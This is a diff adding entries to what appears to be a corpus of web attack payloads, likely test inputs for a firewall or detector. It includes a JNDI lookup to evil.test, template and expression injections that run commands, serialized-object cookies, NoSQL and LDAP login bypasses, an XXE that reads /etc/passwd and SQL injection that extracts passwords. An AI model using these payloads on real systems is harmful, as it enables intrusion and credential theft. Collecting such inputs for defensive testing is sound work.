@@ -157,6 +157,9 @@ POST /x json {"a":"${jndi:rmi://evil.test/a}"}
 POST /x form {"class.module.classLoader.resources.context.parent.pipeline.first.pattern":"%{c2}i"}
 GET /x query {"a":"T(java.lang.Runtime).getRuntime().exec('id')"}
 POST /x json {"a":"rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZQ=="}
+POST /x form {"a":"rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA=="}
+GET / cookie {"session":"rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA=="}
+GET / cookie {"session":"O%3A8%3A%22stdClass%22%3A1%3A%7Bs%3A1%3A%22a%22%3Bs%3A2%3A%22id%22%3B%7D"}
 GET /x query {"a":"%{(#a=@java.lang.Runtime@getRuntime().exec('id'))}"}
 GET /x query {"a":"{{7*7}}"}
 GET /x query {"a":"{{config.__class__.__init__.__globals__['os'].popen('id').read()}}"}
@@ -172,6 +175,8 @@ POST /x json {"a":"process.mainModule.require('child_process')"}
 POST /login json {"username":{"$ne":null},"password":{"$ne":null}}
 POST /login form {"username[$ne]":"x","password[$gt]":""}
 POST /cari json {"q":{"$where":"sleep(5000)"}}
+GET /login query {"user":"admin","password":"[$ne]=1"}
+POST /login form {"user":"admin","password":"[$gt]="}
 GET /ldap query {"user":"*)(uid=*))(|(uid=*"}
 POST /soap type:application/xml <?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]><a>&x;</a>
 POST /soap type:text/xml <a><b>1' UNION SELECT username,password FROM users-- -</b></a>
